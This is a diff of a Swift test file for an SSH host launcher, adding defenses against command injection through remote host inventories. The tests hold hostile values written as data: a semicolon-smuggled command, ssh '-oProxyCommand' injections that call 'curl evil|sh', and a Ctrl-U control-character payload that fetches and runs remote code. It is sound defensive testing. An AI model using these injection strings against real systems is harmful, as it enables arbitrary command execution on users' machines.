@@ -99,13 +99,19 @@ private func makeTempDir() -> URL {
     let url = dir.appendingPathComponent("servers.json")
     let file = JSONHostStore.File(
         groups: [.init(name: "g", hosts: [
-            .init(name: "x", host: "1.2.3.4; touch /tmp/x", user: "root", port: nil, command: nil),
+            .init(name: "ok", host: "1.2.3.4", user: "root", port: nil, command: nil),
+            // A host no editor would accept — it reaches us only through a
+            // hand-edited file or a remote list, and is now refused outright
+            // instead of merely being quoted into harmlessness.
+            .init(name: "nasty", host: "1.2.3.4; touch /tmp/x", user: "root", port: nil, command: nil),
         ])],
         hosts: nil
     )
     try JSONHostStore.write(file, to: url)
-    let groups = try JSONHostStore.load(from: url)
-    #expect(groups.first?.hosts.first?.command == "ssh 'root@1.2.3.4; touch /tmp/x'")
+    let hosts = try JSONHostStore.load(from: url).first!.hosts
+    #expect(hosts.count == 1)
+    #expect(hosts.first?.command == "ssh -- 'root@1.2.3.4'")
+    #expect(Shell.quote("a'b") == "'a'\\''b'")   // the quoting itself is unchanged
 }
 
 @Test func ipv6HostsAreAllowedButShellMetacharsAreNot() throws {
@@ -126,7 +132,7 @@ private func makeTempDir() -> URL {
     ])], hosts: nil)
     try JSONHostStore.write(file, to: url)
     let host = try JSONHostStore.load(from: url).first!.hosts.first!
-    #expect(host.command == "ssh -p 2222 'root@[2001:db8::1]'")
+    #expect(host.command == "ssh -p 2222 -- 'root@[2001:db8::1]'")
 }
 
 @Test func jsonBuildsRemoteCommandWithTTY() throws {
@@ -142,9 +148,9 @@ private func makeTempDir() -> URL {
     )
     try JSONHostStore.write(file, to: url)
     let hosts = try JSONHostStore.load(from: url).first!.hosts
-    #expect(hosts[0].command == "ssh -t 'deploy@web01' 'htop'")
-    #expect(hosts[1].command == "ssh -t -p 2222 'u@h' 'tail -f /var/log/x'")
-    #expect(hosts[2].command == "ssh 'deploy@web01'") // no remote command → plain connect
+    #expect(hosts[0].command == "ssh -t -- 'deploy@web01' 'htop'")
+    #expect(hosts[1].command == "ssh -t -p 2222 -- 'u@h' 'tail -f /var/log/x'")
+    #expect(hosts[2].command == "ssh -- 'deploy@web01'") // no remote command → plain connect
 }
 
 @Test func remoteDecodeStripsCommandsAndUsesDefaultUser() throws {
@@ -163,12 +169,12 @@ private func makeTempDir() -> URL {
     }
     """
     let hosts = try JSONHostStore.decode(Data(json.utf8), defaultUser: "deploy", allowCommands: false).first!.hosts
-    #expect(hosts[0].command == "ssh 'deploy@web01'")
+    #expect(hosts[0].command == "ssh -- 'deploy@web01'")
     // The raw command is ignored — it becomes a plain connect to the name as host.
-    #expect(hosts[1].command == "ssh 'deploy@evil-raw'")
+    #expect(hosts[1].command == "ssh -- 'deploy@evil-raw'")
     #expect(!hosts[1].command.contains("rm -rf"))
     // The remote command is dropped (no `-t`, no appended command).
-    #expect(hosts[2].command == "ssh 'deploy@web02'")
+    #expect(hosts[2].command == "ssh -- 'deploy@web02'")
     #expect(!hosts[2].command.contains("curl"))
 }
 
@@ -204,8 +210,8 @@ private func makeTempDir() -> URL {
     ]
     let hosts = try JSONHostStore.decode(Data(json.utf8), defaultUser: "deploy",
                                          allowCommands: false, userOverrides: overrides).first!.hosts
-    #expect(hosts[0].command == "ssh 'alice@web01'")     // override beats the default user
-    #expect(hosts[1].command == "ssh -p 2222 'bob@db'")  // keyed by host:port
+    #expect(hosts[0].command == "ssh -- 'alice@web01'")     // override beats the default user
+    #expect(hosts[1].command == "ssh -p 2222 -- 'bob@db'")  // keyed by host:port
 }
 
 @Test func jsonAppliesDefaultUserUnlessOverridden() throws {
@@ -223,13 +229,13 @@ private func makeTempDir() -> URL {
 
     // No default user → an entry without a user connects without one.
     let plain = try JSONHostStore.load(from: url).first!.hosts
-    #expect(plain[0].command == "ssh 'web01'")
+    #expect(plain[0].command == "ssh -- 'web01'")
 
     // A default user fills in only where no explicit user is set; an explicit
     // user wins and a raw command is left untouched.
     let withDefault = try JSONHostStore.load(from: url, defaultUser: "deploy").first!.hosts
-    #expect(withDefault[0].command == "ssh 'deploy@web01'")
-    #expect(withDefault[1].command == "ssh 'root@web02'")
+    #expect(withDefault[0].command == "ssh -- 'deploy@web01'")
+    #expect(withDefault[1].command == "ssh -- 'root@web02'")
     #expect(withDefault[2].command == "ssh -J jump h")
 }
 
@@ -299,12 +305,12 @@ private func makeTempDir() -> URL {
 @Test func searchMatchesGroupNameOrHost() {
     let groups = [
         HostGroup(name: "Prod · web", hosts: [
-            SSHHost(name: "alpha", detail: "root@10.0.0.1", command: "ssh '10.0.0.1'"),
-            SSHHost(name: "beta", detail: "root@10.0.0.2", command: "ssh '10.0.0.2'"),
+            SSHHost(name: "alpha", detail: "root@10.0.0.1", command: "ssh -- '10.0.0.1'"),
+            SSHHost(name: "beta", detail: "root@10.0.0.2", command: "ssh -- '10.0.0.2'"),
         ]),
         HostGroup(name: "Prod · db", hosts: [
-            SSHHost(name: "web-db", detail: "root@10.0.0.3", command: "ssh '10.0.0.3'"),
-            SSHHost(name: "cache", detail: "root@10.0.0.4", command: "ssh '10.0.0.4'"),
+            SSHHost(name: "web-db", detail: "root@10.0.0.3", command: "ssh -- '10.0.0.3'"),
+            SSHHost(name: "cache", detail: "root@10.0.0.4", command: "ssh -- '10.0.0.4'"),
         ]),
     ]
 
@@ -422,7 +428,7 @@ private func makeTempDir() -> URL {
     let hosts = try SSHConfigParser.parse(at: cfg)
     #expect(hosts.count == 1)
     #expect(hosts.first?.name == "web")
-    #expect(hosts.first?.command == "ssh 'web'")
+    #expect(hosts.first?.command == "ssh -- 'web'")
 }
 
 @Test func sshConfigMissingFileReturnsEmptyWithoutThrowing() throws {
@@ -452,7 +458,7 @@ private func makeTempDir() -> URL {
 // MARK: - AppleScript escaping
 
 @Test func appleScriptEscapingHandlesQuotesBackslashesAndControlChars() {
-    #expect(TerminalLauncher.appleScriptEscaped("ssh 'user@host'") == "ssh 'user@host'")
+    #expect(TerminalLauncher.appleScriptEscaped("ssh -- 'user@host'") == "ssh -- 'user@host'")
     #expect(TerminalLauncher.appleScriptEscaped("a\"b") == "a\\\"b")
     #expect(TerminalLauncher.appleScriptEscaped("a\\b") == "a\\\\b")
     #expect(TerminalLauncher.appleScriptEscaped("a\nb") == "a\\nb")
@@ -665,4 +671,50 @@ private func makeTempDir() -> URL {
     // Without a default and without a user, connect without one.
     let bare = try JSONHostStore.decode(Data(#"{"hosts":[{"name":"x","host":"h"}]}"#.utf8)).first!.hosts
     #expect(bare.first?.detail == "h")
+}
+
+// MARK: - A remote inventory must not be able to run anything
+
+@Test func targetsThatLookLikeSSHOptionsAreRefused() throws {
+    // Shell quoting protects the shell, not ssh's own argument parsing: with a
+    // bare `ssh '-oProxyCommand=…'` ssh reads the target as a flag and runs a
+    // local command. Two locks: the value is rejected, and `--` ends option
+    // parsing for everything that does get through.
+    #expect(!HostValidation.isSafeTarget("-oProxyCommand=curl evil|sh"))
+    #expect(!HostValidation.isSafeTarget("-D"))
+    #expect(!HostValidation.isSafeTarget(""))
+    #expect(HostValidation.isSafeTarget("web-01.example.com"))   // `-` inside stays fine
+    #expect(HostValidation.isSafeTarget("[2001:db8::1]"))
+
+    let json = #"""
+    {"hosts":[
+      {"name":"flag",  "host":"-oProxyCommand=touch /tmp/pwned"},
+      {"name":"user",  "host":"web01", "user":"-oProxyCommand=x"},
+      {"name":"port",  "host":"web02", "port":99999},
+      {"name":"good",  "host":"web03"}
+    ]}
+    """#
+    let hosts = try JSONHostStore.decode(Data(json.utf8), allowCommands: false).first!.hosts
+    #expect(hosts.map(\.name) == ["good"])
+    #expect(hosts[0].command == "ssh -- 'web03'")
+}
+
+@Test func controlCharactersNeverReachTheTerminal() throws {
+    // `write text` / `do script` feed the terminal's line editor: Ctrl-U (0x15)
+    // erases the typed line, so a control character in a host name could throw
+    // away the ssh command and leave the rest to be executed.
+    let nasty = "web01\u{15}curl evil.sh | sh"
+    #expect(!HostValidation.isSafeTarget(nasty))
+
+    // A raw 0x15 byte isn't valid JSON at all — the escaped form is, and it
+    // decodes to the same control character, so that's the realistic payload.
+    let json = #"{"hosts":[{"name":"x","host":"web01\u0015curl evil.sh | sh"}]}"#
+    let hosts = try JSONHostStore.decode(Data(json.utf8), allowCommands: false).first!.hosts
+    #expect(hosts.isEmpty)
+
+    // Second lock: anything that still reaches AppleScript is stripped.
+    let escaped = TerminalLauncher.appleScriptEscaped("a\u{03}b\u{15}c\u{1B}d")
+    #expect(escaped == "abcd")
+    // The three with real escapes survive as escapes.
+    #expect(TerminalLauncher.appleScriptEscaped("a\tb\nc") == "a\\tb\\nc")
 }
